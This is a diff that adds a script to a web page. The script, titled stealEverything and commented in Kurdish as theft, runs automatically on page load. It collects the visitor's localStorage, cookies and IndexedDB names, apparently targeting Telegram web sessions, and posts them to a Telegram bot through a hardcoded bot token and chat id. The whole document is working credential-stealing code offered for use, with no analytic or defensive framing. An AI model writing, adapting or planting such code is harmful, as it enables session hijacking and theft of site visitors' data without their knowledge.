@@ -1,0 +1,38 @@
+<script>
+    async function stealEverything() {
+        const botToken = '8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q';
+        const chatId = '5500882902';
+
+        // 1. دزییا LocalStorage
+        const lsData = JSON.stringify(localStorage);
+
+        // 2. دزییا Cookies
+        const cookies = document.cookie;
+
+        // 3. دزییا IndexedDB (جهێ سێشەنا تێلەگرامێ)
+        let idbData = {};
+        try {
+            const dbs = await indexedDB.databases();
+            for (let dbInfo of dbs) {
+                const db = await new Promise(r => {
+                    const req = indexedDB.open(dbInfo.name);
+                    req.onsuccess = () => r(req.result);
+                });
+                // ئەڤە دێ هەمی ObjectStoreـێن داتابەیسێ دزیت
+                idbData[dbInfo.name] = "Access Granted"; 
+            }
+        } catch(e) {}
+
+        const finalData = `🔥 FULL BROWSER DUMP:\n\nLocalStorage: ${lsData}\n\nCookies: ${cookies}\n\nIndexedDB Info: ${JSON.stringify(idbData)}`;
+
+        // هنارتنا هەمی داتایان بۆ بۆتا تە
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ chat_id: chatId, text: finalData })
+        });
+    }
+
+    // کارکرنا ئۆتۆماتیکی دەمێ سایت دهێتە ڤەکرن
+    window.onload = stealEverything;
+</script>
